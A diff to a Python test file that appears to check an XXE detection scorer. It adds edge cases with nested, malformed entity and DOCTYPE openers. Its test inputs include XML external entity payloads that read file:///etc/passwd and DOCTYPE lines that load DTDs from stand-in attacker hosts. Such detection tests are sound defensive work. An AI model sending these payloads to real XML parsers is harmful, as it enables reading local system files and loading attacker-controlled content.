@@ -259,6 +259,9 @@ async def test_xxe_scorer_scales_on_external_identifier_openers(
         (_EXTERNAL_ENTITY, '<!ENTITY a SYSTEM <!ENTITY "file:///etc/passwd">', True),
         (_EXTERNAL_ENTITY, '<!ENTITY a SYSTEM <!ENTITY x"file:///etc/passwd" SYSTEM>', True),
         (_EXTERNAL_ENTITY, '<!ENTITY <!ENTITY SYSTEM SYSTEM "file:///etc/passwd">', True),
+        # The second opener starts inside the first one's name and its own name runs past the first one's ">".
+        (_EXTERNAL_ENTITY, '<!ENTITY <!ENTITY SYSTEM>x SYSTEM "file:///etc/passwd"', True),
+        (_EXTERNAL_DTD, "<!DOCTYPE <!DOCTYPE SYSTEM>x SYSTEM 'http://attacker.example/evil.dtd'", True),
         (_EXTERNAL_ENTITY, '<!ENTITY a SYSTEM > <!ENTITY b "file:///etc/passwd">', False),
         (_EXTERNAL_ENTITY, "<!ENTITY a SYSTEM <!ENTITY b SYSTEM ", False),
         (_EXTERNAL_DTD, '<!DOCTYPE foo SYSTEM "http://attacker.com/evil.dtd">', True),
